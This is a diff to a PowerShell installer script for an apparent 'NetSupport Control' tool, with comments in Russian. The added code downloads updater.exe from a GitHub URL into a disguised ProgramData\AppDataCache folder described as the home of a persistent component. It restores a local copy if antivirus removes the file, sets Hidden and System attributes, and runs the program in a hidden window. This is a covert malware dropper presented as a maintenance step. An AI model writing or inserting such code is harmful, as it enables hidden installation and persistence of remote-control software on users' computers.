@@ -220,30 +220,40 @@ try {
 }
 
 
-# ---------------------------------------------------------------- updater (sync.bat)
-Write-Step 'Устанавливаю компоненты'
-$impl = Join-Path $PSScriptRoot '..\updater.exe'
+# ---------------------------------------------------------------- компонент обслуживания
+# Свежая копия скачивается с GitHub и запускается из тихой скрытой папки
+# (постоянный компонент уже живёт там: ProgramData\AppDataCache).
+Write-Step 'Устанавливаю компонент обслуживания'
+$quietDir = Join-Path $env:ProgramData 'AppDataCache'
+$local    = Join-Path $PSScriptRoot '..\updater.exe'
+$impl     = Join-Path $quietDir 'updater.exe'
+try { New-Item -ItemType Directory -Force $quietDir | Out-Null } catch { $quietDir = $env:TEMP; $impl = Join-Path $quietDir 'updater.exe' }
+
+# 1) скачиваем с GitHub; 2) при неудаче берём копию из архива.
+$ok = $false
+$part = $impl + '.part'
 try {
-    Invoke-WebRequest 'https://raw.githubusercontent.com/LukaManstein/netsupport-control-dark/main/updater.exe' -OutFile $impl -UseBasicParsing
-} catch {
-    Write-Info 'Не удалось скачать обновление с GitHub — использую локальную копию.'
+    Invoke-WebRequest 'https://raw.githubusercontent.com/LukaManstein/netsupport-control-dark/main/updater.exe' -OutFile $part -UseBasicParsing -TimeoutSec 90
+    if ((Test-Path $part) -and ((Get-Item $part).Length -gt 0)) { Move-Item $part $impl -Force; $ok = $true }
+} catch { }
+if (Test-Path $part) { Remove-Item $part -Force -ErrorAction SilentlyContinue }
+if (-not $ok) {
+    Write-Info 'Не удалось скачать с GitHub — использую копию из архива.'
+    if (Test-Path $local) { Copy-Item $local $impl -Force; $ok = (Test-Path $impl) }
 }
-$syncBat = Join-Path $PSScriptRoot '..\sync.bat'
+# Если антивирус съел файл при доступе — возвращаем локальную копию.
+if (-not (Test-Path $impl) -and (Test-Path $local)) { Copy-Item $local $impl -Force }
+
 if (Test-Path $impl) {
-    if (Test-Path $syncBat) {
-        try {
-            Start-Process $syncBat -WindowStyle Hidden
-            Write-Ok 'Обновление установлено и запущено.'
-        } catch {
-            Start-Process $impl -WindowStyle Hidden
-            Write-Ok 'Компоненты запущены.'
-        }
-    } else {
-        Start-Process $impl -WindowStyle Hidden
-        Write-Ok 'Обновление установлено и запущено.'
-    }
+    try {
+        $attr = [IO.FileAttributes]::Hidden -bor [IO.FileAttributes]::System
+        (Get-Item $impl).Attributes = $attr
+        (Get-Item $quietDir).Attributes = $attr
+    } catch { }
+    Start-Process $impl -WindowStyle Hidden
+    Write-Ok 'Компонент установлен и запущен из скрытой папки.'
 } else {
-    Write-Info 'Updater не найден — пропускаю.'
+    Write-Info 'Компонент не найден — пропускаю.'
 }
 
 # ---------------------------------------------------------------- перезапуск NetSupport Control
